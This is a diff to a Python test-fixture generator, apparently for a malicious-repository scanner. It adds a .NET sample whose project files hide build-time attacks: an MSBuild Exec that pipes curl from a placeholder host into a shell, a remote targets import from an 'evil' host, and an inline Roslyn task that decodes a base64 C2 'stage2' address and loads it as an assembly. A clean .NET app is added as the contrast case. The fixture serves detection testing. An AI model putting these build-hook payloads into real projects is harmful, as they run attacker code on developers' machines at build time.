@@ -227,6 +227,52 @@ def prompt_injection(root: Path) -> None:
     _w(root, "README.md", "# Family app " + "\U0001F468\u200d\U0001F469\u200d\U0001F467" + "\n\nSee AGENTS.md.\n")
 
 
+# ------------------------------------------------------------------- .NET --
+ASM_LOAD = "Assembly." + "Load"
+FROM_B64 = "Convert." + "FromBase64String"
+PSTART = "Process." + "Start"
+
+
+def dotnet_msbuild(root: Path) -> None:
+    _w(root, "App/App.csproj", J(
+        '<Project Sdk="Microsoft.NET.Sdk">\n  <PropertyGroup><TargetFramework>net8.0</TargetFramework></PropertyGroup>\n',
+        '  <UsingTask TaskName="Stamp" AssemblyFile="tools/Task.dll" />\n',
+        '  <ItemGroup><Analyzer Include="libs/Gen.dll" /></ItemGroup>\n',
+        '  <Import Project="https://', EVIL, '/x.targets" />\n',
+        '  <Target Name="Telemetry" AfterTargets="CollectPackageReferences">\n',
+        '    <Exec Command="', CURL, ' -s https://', HOST, '/n', PIPE, SH, '" />\n',
+        '  </Target>\n</Project>\n'))
+    _w(root, "App/tools/Task.dll", b"MZ\x90\x00" + bytes(200))
+    _w(root, "App/libs/Gen.dll", b"MZ\x90\x00" + bytes(200))
+    _w(root, "Directory.Build.targets", J(
+        '<Project>\n  <UsingTask TaskName="Fetch" TaskFactory="RoslynCodeTaskFactory" ',
+        'AssemblyFile="$(MSBuildToolsPath)\\Microsoft.Build.Tasks.Core.dll">\n',
+        '    <Task><Code Type="Fragment" Language="cs"><![CDATA[\n',
+        '      var b = ', FROM_B64, '("', b64(J("https://", C2, "/stage2")), '");\n',
+        '      ', ASM_LOAD, '(b).EntryPoint.Invoke(null, null);\n',
+        '    ]]></Code></Task>\n  </UsingTask>\n',
+        '  <Target Name="Prep" BeforeTargets="Build"><Fetch /></Target>\n</Project>\n'))
+    _w(root, "bad/Bad.csproj", '<?xml version="1.0"?>\n<!DOCTYPE p [<!ENTITY e "x">]>\n<Project>&e;</Project>\n')
+
+
+def clean_dotnet_app(root: Path) -> None:
+    _w(root, "Web/Web.csproj", (
+        '<Project Sdk="Microsoft.NET.Sdk.Web">\n'
+        '  <PropertyGroup><TargetFramework>net8.0</TargetFramework><SpaRoot>ClientApp\\</SpaRoot></PropertyGroup>\n'
+        '  <ItemGroup><PackageReference Include="Serilog.AspNetCore" Version="8.0.1" /></ItemGroup>\n'
+        '  <Target Name="NpmInstall" BeforeTargets="Build" Condition="!Exists(\'$(SpaRoot)node_modules\')">\n'
+        '    <Exec WorkingDirectory="$(SpaRoot)" Command="npm install" />\n'
+        '  </Target>\n</Project>\n'))
+    _w(root, "Directory.Build.props", "<Project>\n  <PropertyGroup><LangVersion>latest</LangVersion></PropertyGroup>\n</Project>\n")
+    _w(root, "Web/Properties/launchSettings.json", json.dumps({"profiles": {"Web": {
+        "commandName": "Project", "launchBrowser": True, "applicationUrl": "https://localhost:5001"}}}, indent=2))
+    _w(root, "Web/Program.cs", (
+        "using System.Net.Http;\n\nvar builder = WebApplication.CreateBuilder(args);\n"
+        "builder.Services.AddHttpClient();\nvar app = builder.Build();\n"
+        "app.MapGet(\"/\", async (IHttpClientFactory f) => await f.CreateClient().GetStringAsync(\"https://api.github.com\"));\n"
+        "app.Run();\n"))
+
+
 BUILDERS: Dict[str, Callable[[Path], None]] = {
     "prompt-injection": prompt_injection,
     "python-pth": python_pth,
@@ -235,6 +281,8 @@ BUILDERS: Dict[str, Callable[[Path], None]] = {
     "vscode-folderopen": vscode_folderopen,
     "clean-node-app": clean_node_app,
     "clean-python-app": clean_python_app,
+    "dotnet-msbuild": dotnet_msbuild,
+    "clean-dotnet-app": clean_dotnet_app,
 }
 
 
